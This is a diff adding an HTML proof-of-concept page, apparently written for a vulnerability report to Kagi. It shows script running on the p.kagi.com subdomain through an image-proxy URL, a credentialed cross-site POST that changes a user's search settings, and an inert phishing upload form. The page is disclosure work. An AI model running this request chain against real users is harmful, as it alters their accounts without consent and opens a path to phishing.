@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Kagi p.kagi.com PoC</title>
+<style>
+  body { font-family: system-ui, sans-serif; max-width: 720px; margin: 40px auto; padding: 0 16px; line-height: 1.5; color: #222; }
+  .box { border: 1px solid #ccc; border-radius: 8px; padding: 16px; margin: 16px 0; }
+  .ok { color: #0a7a2f; font-weight: 600; }
+  .warn { color: #b00020; font-weight: 600; }
+  button { padding: 8px 14px; margin: 4px 4px 4px 0; cursor: pointer; }
+  code { background: #f3f3f3; padding: 2px 4px; border-radius: 4px; }
+  #log { background: #111; color: #0f0; padding: 10px; border-radius: 6px; font-family: monospace; font-size: 13px; white-space: pre-wrap; min-height: 60px; }
+</style>
+</head>
+<body>
+<h1>Security research PoC: script execution on p.kagi.com</h1>
+<p>Proof of concept for a report to <code>security@kagi.com</code>. It performs no action until a button is clicked, and it sends no data to any third party.</p>
+
+<div class="box">
+  <h2>1. Where is this page running?</h2>
+  <p>Current origin: <span id="origin" class="ok"></span></p>
+  <p id="originNote"></p>
+</div>
+
+<div class="box">
+  <h2>2. Same-site request to kagi.com (CSRF impact)</h2>
+  <p>Sends one POST to <code>https://kagi.com/settings</code> that turns <b>"Open advanced search on landing page"</b> ON (Settings &gt; Search). Harmless and reversible. The other search settings are sent with Kagi's default values.</p>
+  <button id="flipOn">Turn setting ON (demo)</button>
+  <button id="flipOff">Revert: turn setting OFF</button>
+  <p>Then check: <a href="https://kagi.com/settings/search" target="_blank" rel="noopener">kagi.com/settings/search</a></p>
+</div>
+
+<div class="box">
+  <h2>3. Phishing surface (inert demo)</h2>
+  <p>An attacker could show any form here under a real <code>p.kagi.com</code> address. This upload box is <b>inert</b>: the file stays in your browser and is never uploaded.</p>
+  <input type="file" id="file">
+  <p id="fileInfo"></p>
+  <div id="preview" style="margin-top: 10px;"></div>
+</div>
+
+<h3>Log</h3>
+<div id="log"></div>
+
+<script>
+  const log = (m) => { document.getElementById('log').textContent += new Date().toISOString().slice(11,19) + '  ' + m + '\n'; };
+
+  // 1. Origin proof
+  document.getElementById('origin').textContent = location.origin;
+  document.getElementById('originNote').innerHTML = location.hostname.endsWith('kagi.com')
+    ? '<span class="warn">This attacker-controlled script is running on a kagi.com subdomain.</span>'
+    : 'Not on kagi.com yet. Open this page through https://assistant.kagi.com/api/image-proxy?url=&lt;this page URL&gt;';
+  log('Script executed on ' + location.origin);
+
+  // 2. Same-site POST. Defaults mirror the Settings > Search form.
+  function searchSettings(landingOn) {
+    const pairs = [
+      ['search_suggestions','on'],['search_suggestions','false'],
+      ['search_suggestions_details','on'],['search_suggestions_details','false'],
+      ...(landingOn ? [['landing_advanced_search_open','on']] : []),
+      ['landing_advanced_search_open','false'],
+      ['grouped_results','on'],['grouped_results','false'],
+      ['results_per_page','false'],['verbatim_mode','false'],
+      ['exclude_paywalled_websites','false'],['result_snippet_length','1'],
+      ['search_bangs','on'],['search_bangs','false'],['quick_bangs_whitelist',''],
+      ['search_snaps','on'],['search_snaps','false'],['quick_snaps_whitelist',''],
+      ['safe_search','on'],['safe_search','false'],
+      ['image_safe_search','on'],['image_safe_search','false'],
+      ['video_declickbait_thumbnail','0'],['video_declickbait_title','0'],['video_playback_mode','0']
+    ];
+    const b = new URLSearchParams();
+    pairs.forEach(([k,v]) => b.append(k, v));
+    return b;
+  }
+  async function send(landingOn) {
+    try {
+      // no-cors: the response can't be read, but the browser still sends the request
+      // with the user's SameSite=Lax kagi.com cookie, because p.kagi.com is same-site.
+      await fetch('https://kagi.com/settings', { method: 'POST', mode: 'no-cors', credentials: 'include', body: searchSettings(landingOn) });
+      log('POST sent to https://kagi.com/settings (landing_advanced_search_open=' + (landingOn ? 'on' : 'off') + ')');
+      log('Check kagi.com/settings/search to confirm the change.');
+    } catch (e) { log('Request failed: ' + e); }
+  }
+  document.getElementById('flipOn').onclick = () => send(true);
+  document.getElementById('flipOff').onclick = () => send(false);
+
+// 3. Inert file input: shows info and local preview, never uploads
+let currentObjectUrl = null;
+
+document.getElementById('file').onchange = (e) => {
+  const f = e.target.files[0];
+  const fileInfo = document.getElementById('fileInfo');
+  const preview = document.getElementById('preview');
+
+  // Clear previous preview and free up memory
+  preview.innerHTML = '';
+  if (currentObjectUrl) {
+    URL.revokeObjectURL(currentObjectUrl);
+    currentObjectUrl = null;
+  }
+
+  if (!f) {
+    fileInfo.textContent = '';
+    return;
+  }
+
+  fileInfo.textContent = `Selected "${f.name}" (${f.size} bytes). Not uploaded anywhere.`;
+  log('File selected locally (not sent): ' + f.name);
+
+  // Trigger preview based on file type
+  if (f.type.startsWith('image/')) {
+    currentObjectUrl = URL.createObjectURL(f);
+    const img = document.createElement('img');
+    img.src = currentObjectUrl;
+    img.alt = f.name;
+    img.style.maxWidth = '100%';
+    img.style.maxHeight = '300px';
+    img.style.borderRadius = '4px';
+    preview.appendChild(img);
+
+  } else if (f.type === 'application/pdf') {
+    currentObjectUrl = URL.createObjectURL(f);
+    const iframe = document.createElement('iframe');
+    iframe.src = currentObjectUrl;
+    iframe.style.width = '100%';
+    iframe.style.height = '400px';
+    iframe.style.border = '1px solid #ccc';
+    preview.appendChild(iframe);
+
+  } else if (f.type.startsWith('text/') || /\.(json|csv|md|js|html|css)$/i.test(f.name)) {
+    const reader = new FileReader();
+    reader.onload = (event) => {
+      const pre = document.createElement('pre');
+      // Use textContent so HTML/JS files are displayed safely as text and don't execute
+      pre.textContent = event.target.result.slice(0, 5000); 
+      pre.style.maxHeight = '300px';
+      pre.style.overflow = 'auto';
+      pre.style.background = '#f4f4f4';
+      pre.style.padding = '8px';
+      preview.appendChild(pre);
+    };
+    reader.readAsText(f);
+
+  } else {
+    preview.textContent = 'Preview not available for this file type.';
+  }
+};
+</script>
+</body>
+</html>
